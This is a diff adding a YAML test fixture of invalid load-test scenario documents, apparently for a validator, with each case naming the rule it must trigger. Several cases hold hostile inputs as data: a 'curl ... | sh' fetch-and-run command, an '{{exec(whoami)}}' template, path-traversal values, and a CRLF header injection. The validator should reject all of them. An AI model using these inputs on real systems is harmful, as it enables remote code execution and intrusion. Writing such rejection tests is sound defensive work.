@@ -1,0 +1,286 @@
+# Invalid scenario documents, one per rule of the protocol.
+#
+# Each case takes a valid fixture (shop-order-surge.yaml unless "base" names another), makes the one
+# change listed, and names the rule and the place the validator must report. A case with "text" is a
+# whole document, for faults that exist only in the written form.
+#
+#   change: [{ at: [path, to, key], to: value }]     set or add a value
+#   remove: [[path, to, key]]                        delete a key or a list item
+
+# ── Keys and required sections ───────────────────────────────────────
+- name: unknown-top-level-key
+  change: [{ at: [shell], to: "curl http://example.invalid | sh" }]
+  expect: { rule: unknown_key, path: shell }
+- name: unknown-key-in-a-phase
+  change: [{ at: [load, phases, 0, burst], to: true }]
+  expect: { rule: unknown_key, path: "load.phases[0].burst" }
+- name: unknown-key-in-limits
+  change: [{ at: [limits, ignore_ceiling], to: true }]
+  expect: { rule: unknown_key, path: limits.ignore_ceiling }
+- name: limits-missing
+  remove: [[limits]]
+  expect: { rule: required, path: limits }
+- name: system-assertions-missing
+  remove: [[assert, system]]
+  expect: { rule: required, path: assert.system }
+- name: no-requests
+  change: [{ at: [requests], to: [] }]
+  expect: { rule: range, path: requests }
+
+# ── Closed lists ─────────────────────────────────────────────────────
+- name: protocol-version-unknown
+  change: [{ at: [protocol], to: 2 }]
+  expect: { rule: closed_list, path: protocol }
+- name: environment-production
+  change: [{ at: [environment], to: production }]
+  expect: { rule: closed_list, path: environment }
+- name: profile-unknown
+  change: [{ at: [load, profile], to: burst }]
+  expect: { rule: closed_list, path: load.profile }
+- name: metric-unknown
+  change: [{ at: [assert, system, 0, metric], to: p90 }]
+  expect: { rule: closed_list, path: "assert.system[0].metric" }
+- name: operator-unknown
+  change: [{ at: [assert, system, 0, op], to: "==" }]
+  expect: { rule: closed_list, path: "assert.system[0].op" }
+- name: stress-pattern-unknown
+  change: [{ at: [stress], to: { pattern: syn-flood, call: "POST /api/orders", rate: 1/s } }]
+  expect: { rule: closed_list, path: stress.pattern }
+
+# ── Types, names and units ───────────────────────────────────────────
+- name: weight-in-quotes
+  change: [{ at: [requests, 0, weight], to: "40" }]
+  expect: { rule: type, path: "requests[0].weight" }
+- name: weight-zero
+  change: [{ at: [requests, 0, weight], to: 0 }]
+  expect: { rule: range, path: "requests[0].weight" }
+- name: seed-negative
+  change: [{ at: [seed], to: -1 }]
+  expect: { rule: range, path: seed }
+- name: data-list-empty
+  change: [{ at: [data, cards], to: [] }]
+  expect: { rule: range, path: data.cards }
+- name: scenario-name-with-capitals
+  change: [{ at: [scenario], to: Shop_Surge }]
+  expect: { rule: name.format, path: scenario }
+- name: description-empty
+  change: [{ at: [description], to: "   " }]
+  expect: { rule: description.length, path: description }
+- name: rate-without-unit
+  change: [{ at: [load, phases, 0, arrivals], to: 5 }]
+  expect: { rule: rate.format, path: "load.phases[0].arrivals" }
+- name: rate-per-minute
+  change: [{ at: [load, phases, 0, arrivals], to: 300/m }]
+  expect: { rule: rate.format, path: "load.phases[0].arrivals" }
+- name: rate-zero
+  change: [{ at: [load, phases, 0, arrivals], to: 0/s }]
+  expect: { rule: rate.range, path: "load.phases[0].arrivals" }
+- name: duration-with-fraction
+  change: [{ at: [load, phases, 0, duration], to: 1.5m }]
+  expect: { rule: duration.format, path: "load.phases[0].duration" }
+- name: percentage-above-hundred
+  change: [{ at: [assert, system, 1, value], to: 150% }]
+  expect: { rule: percent.format, path: "assert.system[1].value" }
+
+# ── Load ─────────────────────────────────────────────────────────────
+- name: phase-mixes-two-shapes
+  change: [{ at: [load, phases, 0, to], to: 10/s }]
+  expect: { rule: phase.shape, path: "load.phases[0]" }
+- name: phase-half-given
+  remove: [[load, phases, 0, duration]]
+  expect: { rule: phase.shape, path: "load.phases[0]" }
+- name: phase-name-twice
+  change: [{ at: [load, phases, 1, name], to: warm }]
+  expect: { rule: phase.duplicate, path: "load.phases[1].name" }
+- name: steady-profile-that-changes
+  change: [{ at: [load, profile], to: steady }]
+  expect: { rule: load.profile, path: load.profile }
+- name: spike-profile-that-does-not-change
+  base: shop-browse-steady
+  change: [{ at: [load, profile], to: spike }]
+  expect: { rule: load.profile, path: load.profile }
+
+# ── Calls: only a path on the registered target ──────────────────────
+- name: call-with-full-address
+  change: [{ at: [requests, 0, call], to: "GET http://example.invalid/api/products" }]
+  expect: { rule: call.format, path: "requests[0].call" }
+- name: call-with-double-slash
+  change: [{ at: [requests, 0, call], to: "GET //example.invalid/api/products" }]
+  expect: { rule: call.path, path: "requests[0].call" }
+- name: call-climbs-out-of-the-path
+  change: [{ at: [requests, 0, call], to: "GET /api/../admin" }]
+  expect: { rule: call.path, path: "requests[0].call" }
+- name: call-method-unknown
+  change: [{ at: [requests, 0, call], to: "TRACE /api/products" }]
+  expect: { rule: call.format, path: "requests[0].call" }
+- name: call-placeholder-in-query
+  change: [{ at: [requests, 0, call], to: "GET /api/products?id={id}" }]
+  expect: { rule: call.path, path: "requests[0].call" }
+- name: placeholder-without-value
+  remove: [[requests, 1, params]]
+  expect: { rule: call.unbound, path: "requests[1].call" }
+- name: parameter-without-placeholder
+  change: [{ at: [requests, 0, params], to: { id: 1 } }]
+  expect: { rule: params.unused, path: "requests[0].params.id" }
+- name: path-value-that-leaves-the-path
+  change: [{ at: [data, products, 0], to: "1/../../admin" }]
+  expect: { rule: params.unsafe, path: "data.products[0]" }
+- name: path-value-with-a-host
+  change: [{ at: [requests, 1, params, id], to: "@example.invalid" }]
+  expect: { rule: params.unsafe, path: "requests[1].params.id" }
+- name: body-on-a-get
+  change: [{ at: [requests, 0, body], to: { a: 1 } }]
+  expect: { rule: request.body, path: "requests[0].body" }
+- name: request-name-twice
+  change: [{ at: [requests, 1, name], to: browse }]
+  expect: { rule: request.duplicate, path: "requests[1].name" }
+- name: authorization-header
+  change: [{ at: [requests, 0, headers], to: { Authorization: "Bearer abc" } }]
+  expect: { rule: header.refused, path: "requests[0].headers" }
+- name: header-value-with-a-line-break
+  change: [{ at: [requests, 0, headers], to: { x-client: "web\r\nHost: example.invalid" } }]
+  expect: { rule: header.value, path: "requests[0].headers" }
+- name: precondition-that-writes
+  change: [{ at: [precondition, 0, call], to: "POST /api/orders" }]
+  expect: { rule: precondition.method, path: "precondition[0].call" }
+
+# ── Templates: three functions, nothing else ─────────────────────────
+- name: template-function-unknown
+  change: [{ at: [requests, 2, body, card], to: "{{exec(whoami)}}" }]
+  expect: { rule: template.format, path: "requests[2].body" }
+- name: template-inside-other-text
+  change: [{ at: [requests, 2, body, card], to: "card-{{pick(cards)}}" }]
+  expect: { rule: template.format, path: "requests[2].body" }
+- name: template-list-unknown
+  change: [{ at: [requests, 2, body, productId], to: "{{pick(items)}}" }]
+  expect: { rule: template.unknown_list, path: "requests[2].body.productId" }
+- name: template-range-reversed
+  change: [{ at: [requests, 2, body, quantity], to: "{{int(3,1)}}" }]
+  expect: { rule: template.range, path: "requests[2].body" }
+- name: template-in-a-data-list
+  change: [{ at: [data, cards, 0], to: "{{pick(cards)}}" }]
+  expect: { rule: value.type, path: "data.cards[0]" }
+
+# ── Assertions ───────────────────────────────────────────────────────
+- name: assertion-on-unknown-phase
+  change: [{ at: [assert, system, 0], to: { metric: p95, op: "<", value: 800ms, during: peak } }]
+  expect: { rule: phase.unknown, path: "assert.system[0].during" }
+- name: assertion-with-two-bounds
+  change: [{ at: [assert, system, 0, during], to: hold }]
+  expect: { rule: assertion.bound, path: "assert.system[0]" }
+- name: assertion-on-unknown-request
+  change: [{ at: [assert, system, 0, request], to: checkout }]
+  expect: { rule: request.unknown, path: "assert.system[0].request" }
+- name: response-time-given-as-percentage
+  change: [{ at: [assert, system, 0, value], to: 1% }]
+  expect: { rule: time.format, path: "assert.system[0].value" }
+- name: error-rate-without-unit
+  change: [{ at: [assert, system, 1, value], to: 1 }]
+  expect: { rule: percent.format, path: "assert.system[1].value" }
+- name: system-shorthand-not-understood
+  change: [{ at: [assert, system, 0], to: "p95 under 800ms" }]
+  expect: { rule: assertion.shorthand, path: "assert.system[0]" }
+- name: marsad-shorthand-with-unknown-anchor
+  change: [{ at: [assert, marsad, 0], to: "burn band reaches 3 within 5m of saturation" }]
+  expect: { rule: assertion.shorthand, path: "assert.marsad[0]" }
+- name: marsad-anchor-unknown
+  change: [{ at: [assert, marsad, 0, of], to: saturation }]
+  expect: { rule: assertion.anchor, path: "assert.marsad[0].of" }
+- name: marsad-anchor-on-unknown-phase
+  change: [{ at: [assert, marsad, 0, of], to: phase peak start }]
+  expect: { rule: phase.unknown, path: "assert.marsad[0].of" }
+- name: marsad-event-without-a-window
+  remove: [[assert, marsad, 0, within], [assert, marsad, 0, of]]
+  expect: { rule: assertion.window, path: "assert.marsad[0]" }
+- name: marsad-window-half-given
+  remove: [[assert, marsad, 0, of]]
+  expect: { rule: assertion.window, path: "assert.marsad[0]" }
+- name: marsad-two-predicates
+  change: [{ at: [assert, marsad, 0, reaches], to: 2 }]
+  expect: { rule: assertion.predicate, path: "assert.marsad[0]" }
+- name: marsad-band-out-of-range
+  change: [{ at: [assert, marsad, 1, reaches], to: 5 }]
+  expect: { rule: assertion.value, path: "assert.marsad[1].reaches" }
+- name: marsad-gate-unknown
+  change: [{ at: [assert, marsad, 1], to: { observe: gate, stays: open } }]
+  expect: { rule: assertion.value, path: "assert.marsad[1].stays" }
+
+# ── Stress, inputs, search ───────────────────────────────────────────
+- name: large-payload-without-size
+  change: [{ at: [stress], to: { pattern: large-payload, call: "POST /api/orders", rate: 1/s } }]
+  expect: { rule: stress.shape, path: stress }
+- name: stress-on-a-get
+  change: [{ at: [stress], to: { pattern: large-payload, call: "GET /api/products", rate: 1/s, size: 1MB } }]
+  expect: { rule: stress.call, path: stress.call }
+- name: stress-during-unknown-phase
+  change: [{ at: [stress], to: { pattern: large-payload, call: "POST /api/orders", rate: 1/s, size: 1MB, during: peak } }]
+  expect: { rule: phase.unknown, path: stress.during }
+- name: stress-size-too-large
+  change: [{ at: [stress], to: { pattern: large-payload, call: "POST /api/orders", rate: 1/s, size: 64MB } }]
+  expect: { rule: size.range, path: stress.size }
+- name: inputs-field-not-in-any-request
+  change: [{ at: [inputs], to: { mutate: [body.price] } }]
+  expect: { rule: inputs.unknown, path: "inputs.mutate[0]" }
+- name: inputs-field-badly-named
+  change: [{ at: [inputs], to: { mutate: [quantity] } }]
+  expect: { rule: inputs.format, path: "inputs.mutate[0]" }
+- name: search-over-several-phases
+  change: [{ at: [search], to: { to: 150/s, step: 10/s, rest: 30s } }]
+  expect: { rule: search.load, path: search }
+- name: search-that-ends-below-its-start
+  base: shop-find-limit
+  change: [{ at: [search, to], to: 10/s }]
+  expect: { rule: search.range, path: search.to }
+- name: search-with-too-many-steps
+  base: shop-find-limit
+  change: [{ at: [search, step], to: 1/s }]
+  expect: { rule: search.steps, path: search.step }
+
+# ── The scenario's own limits ────────────────────────────────────────
+- name: peak-above-own-limit
+  change: [{ at: [limits, max_arrivals], to: 100/s }]
+  expect: { rule: limits.arrivals, path: limits.max_arrivals }
+- name: stress-pushes-peak-above-own-limit
+  change: [{ at: [stress], to: { pattern: large-payload, call: "POST /api/orders", rate: 40/s, size: 1MB } }]
+  expect: { rule: limits.arrivals, path: limits.max_arrivals }
+- name: longer-than-own-limit
+  change: [{ at: [limits, max_duration], to: 5m }]
+  expect: { rule: limits.duration, path: limits.max_duration }
+- name: search-longer-than-own-limit
+  base: shop-find-limit
+  change: [{ at: [limits, max_duration], to: 10m }]
+  expect: { rule: limits.duration, path: limits.max_duration }
+
+# ── The written document ─────────────────────────────────────────────
+- name: key-written-twice
+  text: |
+    protocol: 1
+    scenario: twice
+    limits: { max_arrivals: 5/s, max_duration: 1m }
+    limits: { max_arrivals: 5000/s, max_duration: 24h }
+  expect: { rule: document.duplicate_key, path: "" }
+- name: key-written-twice-in-json
+  text: '{"protocol": 1, "limits": {"max_arrivals": "5/s"}, "limits": {"max_arrivals": "5000/s"}}'
+  expect: { rule: document.duplicate_key, path: "" }
+- name: yaml-alias
+  text: |
+    protocol: 1
+    data:
+      a: &big [x, x, x, x]
+      b: *big
+  expect: { rule: document.alias, path: "" }
+- name: not-yaml
+  text: "protocol: 1\n  scenario: [unclosed\n"
+  expect: { rule: document.syntax, path: "" }
+- name: two-documents
+  text: "protocol: 1\n---\nprotocol: 1\n"
+  expect: { rule: document.syntax, path: "" }
+- name: a-list-not-a-mapping
+  text: "- protocol: 1\n"
+  expect: { rule: document.type, path: "" }
+- name: key-that-is-not-text
+  text: "protocol: 1\n404: not found\n"
+  expect: { rule: document.type, path: "" }
+- name: number-that-is-not-finite
+  text: "protocol: 1\nseed: .inf\n"
+  expect: { rule: document.type, path: "" }
